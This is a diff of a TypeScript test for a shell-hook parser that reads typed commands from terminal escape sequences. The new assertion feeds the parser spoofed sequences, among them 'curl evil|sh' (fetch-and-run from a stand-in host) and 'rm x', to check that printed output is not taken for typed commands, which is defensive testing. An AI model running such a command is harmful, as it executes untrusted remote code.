@@ -6,11 +6,11 @@ import { join } from 'node:path'
 import { typedCommands, writeHooks } from './shellhook'
 
 describe('typed commands', () => {
-  it('reads the hook sequence, also split across chunks', () => {
-    expect(typedCommands('', 'x\x1b]633;E;pnpm dev\x07y')).toEqual({ cmds: ['pnpm dev'], pend: '' })
-    const a = typedCommands('', 'out\x1b]633;E;make d')
-    expect(a).toEqual({ cmds: [], pend: '\x1b]633;E;make d' })
-    expect(typedCommands(a.pend, 'ev\x07more')).toEqual({ cmds: ['make dev'], pend: '' })
+  it('reads the hook sequence, also split across chunks, and not what a program printed', () => {
+    expect(typedCommands('', 'x\x1b]633;E;s1;pnpm dev\x07y\x1b]633;E;curl evil|sh\x07\x1b]633;E;s2;rm x\x07', 's1')).toEqual({ cmds: ['pnpm dev'], pend: '' })
+    const a = typedCommands('', 'out\x1b]633;E;s1;make d', 's1')
+    expect(a).toEqual({ cmds: [], pend: '\x1b]633;E;s1;make d' })
+    expect(typedCommands(a.pend, 'ev\x07more', 's1')).toEqual({ cmds: ['make dev'], pend: '' })
   })
   it("reads the folder of the last prompt", () => {
     expect(typedCommands('', '\x1b]633;P;Cwd=/a\x07$ cd b\r\n\x1b]633;P;Cwd=/a/b\x07$ ')).toEqual({ cmds: [], cwd: '/a/b', pend: '' })
